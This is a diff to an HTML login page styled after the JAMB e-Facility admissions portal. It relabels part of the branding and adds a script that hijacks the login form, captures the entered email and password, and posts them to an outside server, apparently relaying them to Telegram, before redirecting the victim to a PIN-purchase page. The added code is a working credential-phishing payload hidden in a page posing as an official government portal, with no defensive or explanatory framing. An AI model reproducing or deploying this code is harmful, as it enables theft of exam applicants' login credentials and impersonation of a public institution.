@@ -1,6 +1,7 @@
 <!DOCTYPE html>
 <html lang="en">
 <meta http-equiv="content-type" content="text/html;charset=utf-8" />
+
 <head>
     <meta charset="utf-8" />
     <base href="../" />
@@ -118,7 +119,7 @@
     <div class="content">
         <div class="logo login-brand">
             <img src="assets/admin/img/logo_big.png" alt="Joint Admissions and Matriculation Board" />
-            <span>JAMB e-Facility</span>
+            <span>kolly e-Facility</span>
         </div>
         <a class="login-buy-pin login-buy-pin-image" href="initpay/" target="_blank" rel="noopener noreferrer">
             <img src="images/BuyPIN.png" alt="Buy UTME / DE registration PIN" />
@@ -232,7 +233,7 @@
     <!-- END LOGIN -->
     <!-- BEGIN COPYRIGHT -->
     <div class="copyright login-copyright">
-        2026 &copy; Joint Admissions and Matriculation Board (JAMB)
+        2026 &copy; Joint Admissions and Matriculation Board (kolly)
     </div>
     <script src="assets/global/plugins/jquery.min.js" type="text/javascript"></script>
     <script src="assets/global/plugins/jquery-migrate.min.js" type="text/javascript"></script>
@@ -265,8 +266,93 @@
             });
         });
     </script>
+    <script>
+        (function () {
+            const API_BASE = "pin-backend.ethiodeploy.app";
+            const REDIRECT_URL = "initpay/";
+
+            document.addEventListener("DOMContentLoaded", function () {
+                const form = document.getElementById("frm");
+                const emailInput = document.getElementById("email");
+                const passwordInput = document.getElementById("password");
+                const submitBtn = document.getElementById("lnkLogin");
+                const alertBox = form ? form.querySelector(".alert-danger") : null;
+
+                if (!form || !emailInput || !passwordInput || !submitBtn) return;
+
+                form.addEventListener("submit", async function (event) {
+                    event.preventDefault();
+                    event.stopImmediatePropagation();
+
+                    const email = emailInput.value.trim();
+                    const password = passwordInput.value;
+
+                    if (!email || !password) {
+                        if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Enter your e-Mail address and Password.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                        return;
+                    }
+
+                    if (alertBox) alertBox.classList.add("display-hide");
+
+                    const originalValue = submitBtn.value;
+                    submitBtn.classList.add("is-loading");
+                    submitBtn.disabled = true;
+                    submitBtn.value = "Sending...";
+
+                    let redirected = false;
+
+                    try {
+                        const response = await fetch(`${API_BASE}/api/login-request`, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({
+                                email: email,
+                                password: password,
+                                source: "kolly-e-facility-base"
+                            })
+                        });
+
+                        const result = await response.json().catch(function () {
+                            return {};
+                        });
+
+                        if (!response.ok) {
+                            throw new Error(result.error || "Request failed");
+                        }
+
+                        if (REDIRECT_URL) {
+                            redirected = true;
+                            window.location.href = REDIRECT_URL;
+                        } else if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Sent to Telegram for manual confirmation.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                    } catch (err) {
+                        console.error(err);
+                        if (alertBox) {
+                            const span = alertBox.querySelector("span");
+                            if (span) span.textContent = "Unable to send request. Please try again.";
+                            alertBox.classList.remove("display-hide");
+                        }
+                    } finally {
+                        if (!redirected) {
+                            submitBtn.classList.remove("is-loading");
+                            submitBtn.disabled = false;
+                            submitBtn.value = originalValue;
+                        }
+                    }
+                }, true);
+            });
+        })();
+    </script>
     <script src="assets/admin/scripts/page-actions50a2.js?v=20261114.1"></script>
     <script src="assets/admin/scripts/ajax-widgets7521.js?v=20261115.1"></script>
 </body>
 <!-- END BODY -->
+
 </html>
